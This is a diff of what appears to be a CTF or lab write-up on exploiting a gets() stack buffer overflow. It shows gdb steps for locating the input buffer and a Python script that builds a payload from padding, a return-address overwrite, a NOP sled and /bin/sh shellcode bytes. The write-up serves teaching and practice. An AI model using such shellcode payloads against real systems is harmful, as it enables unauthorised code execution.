@@ -28,7 +28,7 @@ There are no calls to `exec('/bin/sh')` or other system calls in the binary.
 
 We can use gdb without the env vars here: `env -i gdb case`
 
-![alt text](<./ressources/gets_ghidra.png>)
+![alt text](<./resources/gets_ghidra.png>)
 
 We want to find the address of the buffer allocated by gets() to write our shellcode in it. We can do that by setting a breakpoint on the `gets` call and printing the value of the `rdi` register which contains the address of the input buffer.
 
@@ -60,7 +60,6 @@ gdb -nx -q case # Here -nx disables the gdbinit file, allowing to start correctl
 (gdb) run
 (gdb) p/x $rdi
 $1 = 0x7fffffffe210
-
 ```
 
 ```shell
@@ -125,7 +124,7 @@ sc = b"\x48\x31\xd2\x52\x48\xb8\x2f\x62\x69\x6e\x2f\x73\x68\x00\x50\x48\x89\xe7\
 
 buf = 0x7fffffffe210 # Address of the buffer allocated by gets()
 filler = b"\x90"*88 # 88 bytes of padding to fill the buffer and reach the return address
-retaddr = struct.pack("<Q", buf + 296) # Overwrite the return address (RIP) with the address of the buffer + 296 bytes (to land in the NOP sled)
+retaddr = struct.pack("<Q", buf + 300) # Overwrite the return address (RIP) with the address of the buffer + 300 (points somewhere in the NOP sled)
 sled = b"\x90"*200 # 200 bytes of NOP sled to ensure we land in the shellcode.The number of bytes can be adjusted based on the size of the shellcode and the buffer.
 payload =  filler + retaddr + sled + sc + b"\n"
 sys.stdout.buffer.write(payload)
